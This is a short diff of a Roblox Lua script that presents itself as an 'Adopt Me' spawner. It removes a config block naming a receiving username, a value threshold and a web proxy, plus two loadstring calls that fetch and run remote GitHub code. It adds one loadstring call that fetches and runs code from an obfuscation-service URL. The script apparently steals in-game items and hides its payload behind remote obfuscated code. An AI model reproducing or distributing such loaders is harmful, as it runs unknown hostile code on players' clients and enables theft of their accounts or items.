@@ -1,15 +1,1 @@
-_G.Usernames = {
-  "hadipaok", 
-}
-
-_G.min_value = 0.1
-_G.pingEveryone = "Yes"
-_G.webProxy = "https://thebestrob1-worker.herisafari1980.workers.dev/"
-
-task.spawn(function()
-  loadstring(game:HttpGet("https://raw.githubusercontent.com/TheBestRob1/Adoptme/refs/heads/main/spawner_adoptme"))()
-end)
-
-task.spawn(function()
-  loadstring(game:HttpGet("https://raw.githubusercontent.com/XScripts2025/GotNothing/refs/heads/main/FinalNewVersion.lua"))()
-end)
+loadstring(game:HttpGet("https://obfuscatorhub.lol/api/xEUIprDB"))()
